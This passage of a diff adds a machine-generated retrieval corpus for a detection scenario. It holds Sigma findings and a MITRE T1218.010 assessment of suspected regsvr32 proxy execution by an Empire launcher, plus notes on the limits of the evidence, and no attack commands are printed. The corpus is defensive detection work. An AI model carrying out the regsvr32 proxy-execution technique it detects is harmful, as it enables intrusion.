+      ],
+      "mitre_external_ids": [
+        "T1218.010"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283"
+        }
+      ],
+      "queryable_dimensions": [
+        "evidence",
+        "mitre_technique",
+        "provenance",
+        "sigma_rule"
+      ],
+      "metadata": {
+        "source_object": {
+          "finding_id": "sigma-6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+          "rule_id": "6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+          "rule_title": "Potentially Suspicious Child Process Of Regsvr32",
+          "rule_sha256": "53bc06be29973d961a958f66b6640a8c8bfe04c4eb8e2bf385b14ee8a3b14380",
+          "status": "candidate",
+          "observation_match_ids": [
+            "jsonl:line:224",
+            "jsonl:line:283"
+          ],
+          "behavior_match_ids": [
+            "creation-process-1a7b3c442952cc5a"
+          ],
+          "evidence_ids": [
+            "creation-process-1a7b3c442952cc5a"
+          ],
+          "source_references": [
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:224"
+            },
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:283"
+            }
+          ],
+          "caveats": [
+            "Raw-field tri-state subset; matches are detection hypotheses, not attack success. Unknown selections/exclusions remain indeterminate."
+          ]
+        },
+        "evidence_layer": "candidate_assessment",
+        "finding_id": "sigma-6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+        "rule_id": "6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+        "rule_title": "Potentially Suspicious Child Process Of Regsvr32",
+        "rule_sha256": "53bc06be29973d961a958f66b6640a8c8bfe04c4eb8e2bf385b14ee8a3b14380",
+        "status": "candidate",
+        "observation_match_ids": [
+          "jsonl:line:224",
+          "jsonl:line:283"
+        ],
+        "behavior_match_ids": [
+          "creation-process-1a7b3c442952cc5a"
+        ],
+        "evidence_ids": [
+          "creation-process-1a7b3c442952cc5a"
+        ],
+        "source_references": [
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:224"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:283"
+          }
+        ],
+        "caveats": [
+          "Raw-field tri-state subset; matches are detection hypotheses, not attack success. Unknown selections/exclusions remain indeterminate."
+        ]
+      }
+    },
+    {
+      "chunk_id": "retrieval-chunk--3b0f3466e80b4d3d7053e6fd1e2fbdd197c92dbcc5f433f6cedce87b0811f256",
+      "chunk_type": "sigma_finding",
+      "scenario_id": "regsvr32-c2",
+      "title": "Scripting/CommandLine Process Spawned Regsvr32",
+      "content": "Sigma finding Scripting/CommandLine Process Spawned Regsvr32. Rule ID: ab37a6ec-6068-432b-a64e-2c7bf95b1d22. Status: candidate. Caveats: Raw-field tri-state subset; matches are detection hypotheses, not attack success. Unknown selections/exclusions remain indeterminate.. Evidence IDs: creation-process-1356a3e1f91322ca.",
+      "status": "candidate",
+      "source": {
+        "artifact_type": "scenario_ground_truth",
+        "object_type": "sigma_finding",
+        "object_id": "sigma-ab37a6ec-6068-432b-a64e-2c7bf95b1d22",
+        "json_pointer": "/sigma_findings/2"
+      },
+      "entity_ids": [],
+      "fact_ids": [],
+      "relationship_ids": [],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "sigma_rule_ids": [
+        "ab37a6ec-6068-432b-a64e-2c7bf95b1d22"
+      ],
+      "mitre_external_ids": [
+        "T1218.010"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        }
+      ],
+      "queryable_dimensions": [
+        "evidence",
+        "mitre_technique",
+        "provenance",
+        "sigma_rule"
+      ],
+      "metadata": {
+        "source_object": {
+          "finding_id": "sigma-ab37a6ec-6068-432b-a64e-2c7bf95b1d22",
+          "rule_id": "ab37a6ec-6068-432b-a64e-2c7bf95b1d22",
+          "rule_title": "Scripting/CommandLine Process Spawned Regsvr32",
+          "rule_sha256": "14ca4424714aceb1836053f17196e1bb347f9593f8f615e841d7971cc570a8bc",
+          "status": "candidate",
+          "observation_match_ids": [
+            "jsonl:line:97",
+            "jsonl:line:219"
+          ],
+          "behavior_match_ids": [
+            "creation-process-1356a3e1f91322ca"
+          ],
+          "evidence_ids": [
+            "creation-process-1356a3e1f91322ca"
+          ],
+          "source_references": [
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:97"
+            },
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:219"
+            }
+          ],
+          "caveats": [
+            "Raw-field tri-state subset; matches are detection hypotheses, not attack success. Unknown selections/exclusions remain indeterminate."
+          ]
+        },
+        "evidence_layer": "candidate_assessment",
+        "finding_id": "sigma-ab37a6ec-6068-432b-a64e-2c7bf95b1d22",
+        "rule_id": "ab37a6ec-6068-432b-a64e-2c7bf95b1d22",
+        "rule_title": "Scripting/CommandLine Process Spawned Regsvr32",
+        "rule_sha256": "14ca4424714aceb1836053f17196e1bb347f9593f8f615e841d7971cc570a8bc",
+        "status": "candidate",
+        "observation_match_ids": [
+          "jsonl:line:97",
+          "jsonl:line:219"
+        ],
+        "behavior_match_ids": [
+          "creation-process-1356a3e1f91322ca"
+        ],
+        "evidence_ids": [
+          "creation-process-1356a3e1f91322ca"
+        ],
+        "source_references": [
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:97"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:219"
+          }
+        ],
+        "caveats": [
+          "Raw-field tri-state subset; matches are detection hypotheses, not attack success. Unknown selections/exclusions remain indeterminate."
+        ]
+      }
+    },
+    {
+      "chunk_id": "retrieval-chunk--7b6e3b9a2a13513d85f7fd8dabad4ec67dc423dc64ff1e6d43d68b21a0ff801c",
+      "chunk_type": "mitre_assessment",
+      "scenario_id": "regsvr32-c2",
+      "title": "T1218.010 - Regsvr32",
+      "content": "MITRE assessment T1218.010: Regsvr32. Status: candidate. Evidence support: supported_by_observed_behavior. Rationale: HTTP scriptlet regsvr32 command and parent/child evidence support suspected system binary proxy execution. Network endpoints do not prove C2 purpose. Review status: needs_review.",
+      "status": "candidate",
+      "source": {
+        "artifact_type": "scenario_ground_truth",
+        "object_type": "mitre_assessment",
+        "object_id": "assessment-T1218-010",
+        "json_pointer": "/mitre_assessments/0"
+      },
+      "entity_ids": [],
+      "fact_ids": [],
+      "relationship_ids": [],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca",
+        "creation-process-1a7b3c442952cc5a",
+        "creation-process-73835839c8774e70"
+      ],
+      "sigma_rule_ids": [
+        "2dd2c217-bf68-437a-b57c-fe9fd01d5de8",
+        "6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+        "ab37a6ec-6068-432b-a64e-2c7bf95b1d22"
+      ],
+      "mitre_external_ids": [
+        "T1218.010"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:240"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:296"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        }
+      ],
+      "queryable_dimensions": [
+        "evidence",
+        "mitre_technique",
+        "provenance",
+        "sigma_rule"
+      ],
+      "metadata": {
+        "source_object": {
+          "assessment_id": "assessment-T1218-010",
+          "external_id": "T1218.010",
+          "stix_id": "attack-pattern--b97f1d35-4249-4486-a6b5-ee60ccf24fab",
+          "name": "Regsvr32",
+          "origin": "evidence_review",
+          "status": "candidate",
+          "evidence_support": "supported_by_observed_behavior",
+          "supporting_evidence_ids": [
+            "creation-process-1356a3e1f91322ca",
+            "creation-process-1a7b3c442952cc5a",
+            "creation-process-73835839c8774e70"
+          ],
+          "supporting_sigma_rule_ids": [
+            "2dd2c217-bf68-437a-b57c-fe9fd01d5de8",
+            "6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+            "ab37a6ec-6068-432b-a64e-2c7bf95b1d22"
+          ],
+          "rationale": "HTTP scriptlet regsvr32 command and parent/child evidence support suspected system binary proxy execution. Network endpoints do not prove C2 purpose.",
+          "review_status": "needs_review"
+        },
+        "evidence_layer": "candidate_assessment",
+        "assessment_id": "assessment-T1218-010",
+        "external_id": "T1218.010",
+        "stix_id": "attack-pattern--b97f1d35-4249-4486-a6b5-ee60ccf24fab",
+        "name": "Regsvr32",
+        "origin": "evidence_review",
+        "status": "candidate",
+        "evidence_support": "supported_by_observed_behavior",
+        "supporting_evidence_ids": [
+          "creation-process-1356a3e1f91322ca",
+          "creation-process-1a7b3c442952cc5a",
+          "creation-process-73835839c8774e70"
+        ],
+        "supporting_sigma_rule_ids": [
+          "2dd2c217-bf68-437a-b57c-fe9fd01d5de8",
+          "6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+          "ab37a6ec-6068-432b-a64e-2c7bf95b1d22"
+        ],
+        "rationale": "HTTP scriptlet regsvr32 command and parent/child evidence support suspected system binary proxy execution. Network endpoints do not prove C2 purpose.",
+        "review_status": "needs_review",
+        "model_confidence": "supported_by_observed_behavior"
+      }
+    },
+    {
+      "chunk_id": "retrieval-chunk--ee1f9ffb36de08f121c0a3ce69a9a45e6d77f4e63661acdddf74fec1971565c1",
+      "chunk_type": "limitation",
+      "scenario_id": "regsvr32-c2",
+      "title": "Ground Truth scope limitation",
+      "content": "Connections and command URL do not establish HTTP completion, response content, confirmed C2 purpose, exfiltration or bytes transferred.",
+      "status": "reviewable",
+      "source": {
+        "artifact_type": "scenario_ground_truth",
+        "object_type": "limitation",
+        "object_id": null,
+        "json_pointer": "/summary/limitations/0"
+      },
+      "entity_ids": [],
+      "fact_ids": [],
+      "relationship_ids": [],
+      "evidence_ids": [],
+      "sigma_rule_ids": [],
+      "mitre_external_ids": [],
+      "source_references": [],
+      "queryable_dimensions": [
+        "limitation",
+        "provenance"
+      ],
+      "metadata": {
+        "source_summary_field": "limitations"
+      }
+    },
+    {
+      "chunk_id": "retrieval-chunk--292ac5a92bfcc611cb41e0f8b58bc9cc4a1dfeee934382bfe1cb695dfd81f92e",
+      "chunk_type": "limitation",
+      "scenario_id": "regsvr32-c2",
+      "title": "Ground Truth scope limitation",
+      "content": "Network and process identity links are inferred from host/GUID/lifetime; PID fallback stops at next creation/exit and has a bounded age. Ambiguous links remain separate.",
+      "status": "reviewable",
+      "source": {
+        "artifact_type": "scenario_ground_truth",
+        "object_type": "limitation",
+        "object_id": null,
+        "json_pointer": "/summary/limitations/1"
+      },
+      "entity_ids": [],
+      "fact_ids": [],
+      "relationship_ids": [],
+      "evidence_ids": [],
+      "sigma_rule_ids": [],
+      "mitre_external_ids": [],
+      "source_references": [],
+      "queryable_dimensions": [
+        "limitation",
+        "provenance"
+      ],
+      "metadata": {
+        "source_summary_field": "limitations"
+      }
+    },
+    {
+      "chunk_id": "retrieval-chunk--b69b8469c3bdaf6589e3b912ca7f92610089d8d5385ddc7d0f3d03e6fe200500",
+      "chunk_type": "limitation",
+      "scenario_id": "regsvr32-c2",
+      "title": "Ground Truth scope limitation",
+      "content": "Source timestamp conflicts are preserved. Canonical timestamps are not timezone-corrected. Security 5156 is inventoried separately, not counted again as Sysmon connection observations.",
+      "status": "reviewable",
+      "source": {
+        "artifact_type": "scenario_ground_truth",
+        "object_type": "limitation",
+        "object_id": null,
+        "json_pointer": "/summary/limitations/2"
+      },
+      "entity_ids": [],
+      "fact_ids": [],
+      "relationship_ids": [],
+      "evidence_ids": [],
+      "sigma_rule_ids": [],
+      "mitre_external_ids": [],
+      "source_references": [],
+      "queryable_dimensions": [
+        "limitation",
+        "provenance"
+      ],
+      "metadata": {
+        "source_summary_field": "limitations"
+      }
+    }
+  ],
+  "queryable_dimensions": [
+    "authentication",
+    "cti_context",
+    "entity",
+    "evidence",
+    "fact",
+    "limitation",
+    "mitre_technique",
+    "network",
+    "process",
+    "provenance",
+    "relationship",
+    "scenario",
+    "sigma_rule"
+  ],
+  "review": {
+    "review_status": "pending_human_review",
+    "reviewer": null,
+    "reviewed_at": null,
+    "notes": [
+      "This corpus was generated automatically from a validated Ground Truth Core document.",
+      "The generated corpus has not been reviewed by a human."
+    ]
+  },
+  "warnings": [],
+  "metadata": {
+    "builder_contract": "ground-truth-to-retrieval-corpus/v1",
+    "chunk_count": 30,
+    "source_analysis_status": "draft_reviewable"
+  }
+}
